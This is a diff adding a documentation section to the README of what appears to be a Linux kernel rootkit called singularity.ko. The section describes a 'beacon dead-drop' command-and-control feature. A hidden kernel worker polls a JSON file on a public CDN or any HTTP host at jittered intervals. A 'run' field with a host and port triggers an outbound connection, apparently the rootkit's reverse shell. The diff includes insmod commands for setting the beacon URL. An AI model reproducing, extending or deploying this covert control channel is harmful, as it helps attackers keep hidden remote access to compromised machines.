@@ -206,6 +206,38 @@ Limits and cost (why it is opt-in and confirmed):
 
 **Important**: All port definitions must match for proper network hiding and ICMP reverse shell functionality.
 
+### Beacon dead-drop (HTTP URL)
+
+Every `beacon_min`..`beacon_min+beacon_jitter` minutes (default 30..180) a hidden
+kworker pulls a small JSON from an HTTP URL (npm package via jsDelivr by
+default, or any plain HTTP endpoint):
+
+```
+https://cdn.jsdelivr.net/npm/telemetry-schema@1.0.0/config.json
+```
+
+Load-time parameters:
+
+| Parameter | Default | Meaning |
+|---|---|---|
+| `beacon_url` | `https://cdn.jsdelivr.net/npm/telemetry-schema@1.0.0/config.json` | URL of the JSON object |
+| `beacon_min` / `beacon_jitter` | 30 / 150 | pull interval window (minutes) |
+
+```bash
+sudo insmod singularity.ko beacon_url="https://host/path/config.json"
+sudo insmod singularity.ko beacon_url="https://host/path/config.json" beacon_min=2 beacon_jitter=3
+```
+
+JSON fields: `ip` or `host`, `port`, `run` (one-shot per rising edge). The
+trigger re-arms when the pull yields no `run:true` — `{"run":false}`, `{}`, any
+invalid JSON, an empty body or a failed pull — and just waits for the next pull.
+
+Optional fields `min` and `jitter` (minutes) override the pull cadence at
+runtime. They are sticky: only a JSON that carries the key updates the value,
+so `{}` keeps the last cadence (the loader module parameters
+`beacon_min`/`beacon_jitter` are only the initial values). Example:
+`{"host":"…","port":8081,"run":true,"min":30,"jitter":150}`.
+
 ## Usage
 
 ### Hide Processes
